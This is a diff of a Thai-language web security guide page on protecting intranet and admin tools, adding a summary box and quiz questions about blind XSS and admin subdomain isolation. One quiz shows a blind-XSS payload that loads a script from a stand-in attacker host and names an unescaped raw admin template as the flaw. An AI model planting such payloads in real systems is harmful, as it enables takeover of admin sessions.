@@ -3,15 +3,15 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>18 Intranet and Admin Security · Web Security</title>
+<title>18 · ความปลอดภัยของ intranet และระบบ admin · คู่มือความปลอดภัยเว็บ</title>
 <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@400;600&display=swap" rel="stylesheet">
 <link rel="icon" href="../favicon.ico" sizes="32x32">
 <link rel="icon" href="../favicon.svg" type="image/svg+xml">
 <link rel="apple-touch-icon" href="../apple-touch-icon.png">
 <link rel="manifest" href="../site.webmanifest">
 <meta name="theme-color" content="#f6f5f1">
-<link rel="stylesheet" href="../assets/site.css?v=45734ccf2b">
-<script src="../assets/consent.js?v=9320b4a322"></script>
+<link rel="stylesheet" href="../assets/site.css?v=011d9e8f6d">
+<script src="../assets/consent.js?v=62a9ee9371"></script>
 </head>
 <body data-slug="18-intranet-and-admin">
 <div class="win">
@@ -22,7 +22,7 @@
     <span class="langsw" role="group" aria-label="Code examples language"><span class="d">โค้ด:</span><button type="button" data-l="rails">rails</button><button type="button" data-l="node">node</button></span></div>
   <nav class="top" aria-label="Sections"><a href="index.html" title="คู่มือความปลอดภัยเว็บแอปพลิเคชัน">~/</a>
 <a class="trk on" href="index.html#security">#1 ความปลอดภัย</a>
-<a class="trk" href="../s01-ubuntu-server-setup.html">#2 server</a>
+<a class="trk" href="s01-ubuntu-server-setup.html">#2 server</a>
 <a class="trk" href="r01-rails-api-app.html">#3 rails</a>
 <span class="grp">|</span>
 <a href="01-introduction.html" title="บทนำ">01·บทนำ</a>
@@ -60,6 +60,7 @@
 <p class="prompt">guest@websec ~ % <b>man 18-intranet-and-admin</b></p>
 <h1>18 · ความปลอดภัยของ intranet และระบบ admin</h1>
 <p class="lede">เครื่องมือ admin มีอำนาจมากที่สุด สร้างเร็วที่สุด และถูกตรวจน้อยที่สุด ผู้โจมตีรู้ดี ยึด admin ได้คนเดียวก็ได้ผู้ใช้ทุกคน</p>
+<div class="tldr">หน้า Admin คือเป้าหมายหลักของผู้โจมตี ต้องแยกไว้คนละ subdomain หลัง VPN และ MFA ทำการ escape ข้อมูลจากผู้ใช้ทุกจุดที่นำมาแสดง ยืนยันตัวตนซ้ำก่อนทำคำสั่งสำคัญ และบันทึก Audit Log ทุกการกระทำ</div>
 <h2 class="h-danger">ทำไมระบบ admin จึงพิเศษ</h2>
 <p>หน้า admin ทำได้ทุกอย่าง และแสดงสิ่งที่คนทั่วไปพิมพ์เข้ามา: ticket โปรไฟล์ ชื่อไฟล์ เหมาะกับ XSS มาก</p>
 <p>"ระบบภายใน" ไม่ใช่กำแพง เบราว์เซอร์ของพนักงานก็ใช้อ่านอีเมลและท่องเว็บด้วย</p>
@@ -124,13 +125,17 @@ admin.post("/users/:id/role", requireRole("superadmin"), requireRecentAuth(5 * 6
   });
 app.use(vhost("admin.example.com", admin));            <span class="c">// separate host</span></pre>
 </div>
+
+<h2 class="h-try" id="check">ลองเช็กความเข้าใจ</h2>
+<div class="quiz" data-a="2"><p>ลูกค้ากรอกชื่อบริษัทเป็น <code>&lt;script src="https://evil.test/x.js"&gt;&lt;/script&gt;</code> หน้าเว็บสาธารณะ escape ไว้ดีจึงไม่เกิดอะไรขึ้น แต่สคริปต์นี้ยังยึดระบบเราได้อย่างไร?</p><div class="opts"><button type="button">มันไปรันเองในไฟล์ backup ของ PostgreSQL</button><button type="button">มันทำให้ใบรับรอง TLS พัง</button><button type="button">หน้าจอ Admin ภายในเขียนลวกๆ ด้วย <code>&lt;%= raw company.name %&gt;</code> ทันทีที่แอดมินเปิดดูรายการ สคริปต์ก็รันด้วยสิทธิ์แอดมินทันที (Blind XSS)</button><button type="button">มันทะลุผ่าน VPN เข้ามาเองได้</button></div><p class="explain">เครื่องมือภายในต้องแสดงข้อมูลดิบที่คนนอกกรอกเข้ามา พร้อมถือสิทธิ์สูงสุด จึงต้อง escape และใส่ CSP เข้มงวดไม่แพ้เว็บหน้าบ้าน</p></div>
+<div class="quiz" data-a="1"><p>ทำไมการแยกหน้าแอดมินไปไว้ที่ <code>admin.example.com</code> ถึงปลอดภัยกว่า <code>example.com/admin</code> (เมื่อไม่แชร์ Domain ของคุกกี้)?</p><div class="opts"><button type="button">เพราะสแกนเนอร์หา subdomain ไม่เจอ</button><button type="button">เพราะ Same-Origin Policy แยกคุกกี้และ DOM คนละโฮสต์ออกจากกัน ถ้าเว็บหลักโดน XSS ก็ยังขโมย session ของหน้าแอดมินไม่ได้</button><button type="button">เพราะทำให้ Rails จับคู่ route เร็วขึ้น</button><button type="button">เพราะจะได้ไม่ต้องเปิดใช้ MFA</button></div><p class="explain">การแยก origin คู่กับคุกกี้แบบ host-only ช่วยจำกัดวงความเสียหายไม่ให้บั๊กจากเว็บหน้าบ้านลามมายึดระบบแอดมินได้</p></div>
 </div>
 
 <div class="col"><label class="readmark"><input type="checkbox" id="read-18-intranet-and-admin"> ทำเครื่องหมายว่าอ่านหัวข้อ 18 แล้ว</label><div class="pager"><a href="17-dependencies-and-cves.html">◀ 17 Dependency และ CVE</a><a href="19-misconfiguration-and-errors.html">19 การตั้งค่าผิดพลาดและการจัดการ error ▶</a></div></div>
   </main>
   <footer class="site">อ้างอิงจาก <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> และ <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla Web Security Guidelines</a> เขียนสำหรับทีมพัฒนาของเรา ตัวอย่างโค้ดเพื่อการอธิบาย ข้อความในผลการจำลองบางส่วนยังเป็นภาษาอังกฤษ</footer>
 </div>
-<script src="../assets/site.js?v=534952a2d5"></script>
+<script src="../assets/site.js?v=5f3647236f"></script>
 <script src="../assets/pages/18-intranet-and-admin.js?v=6ed6f56b7a"></script>
 </body>
 </html>
